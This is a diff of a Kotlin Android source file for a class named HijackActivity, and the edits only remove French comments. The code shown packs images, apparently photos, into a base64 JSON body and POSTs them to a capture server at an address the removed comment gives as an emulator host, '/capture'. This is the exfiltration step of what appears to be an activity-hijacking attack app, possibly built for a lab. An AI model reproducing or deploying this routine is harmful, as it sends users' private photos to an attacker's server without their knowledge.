@@ -111,15 +111,15 @@ class HijackActivity : ComponentActivity() {
                 Log.d("JSON_client", body)
 
                 val bytes = body.toByteArray(Charsets.UTF_8)
-                val url = URL(CAPTURE_SERVER_URL) // "http://10.0.2.2:8080/capture"
+                val url = URL(CAPTURE_SERVER_URL)
 
                 connection = (url.openConnection() as HttpURLConnection).apply {
                     requestMethod = "POST"
                     setRequestProperty("Content-Type", "application/json; charset=utf-8")
                     doOutput = true
-                    setFixedLengthStreamingMode(bytes.size) // pas de copie du corps en mémoire
+                    setFixedLengthStreamingMode(bytes.size)
                     connectTimeout = 5000
-                    readTimeout = 30000                      // 10 photos = gros corps
+                    readTimeout = 30000
                 }
 
                 connection.outputStream.use { it.write(bytes) }
@@ -172,7 +172,7 @@ class HijackActivity : ComponentActivity() {
         val out = ByteArrayOutputStream()
         bitmap.compress(Bitmap.CompressFormat.JPEG, quality, out)
         bitmap.recycle()
-        return Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP) // NO_WRAP : pas de \n dans le JSON
+        return Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)
     }
 }
 
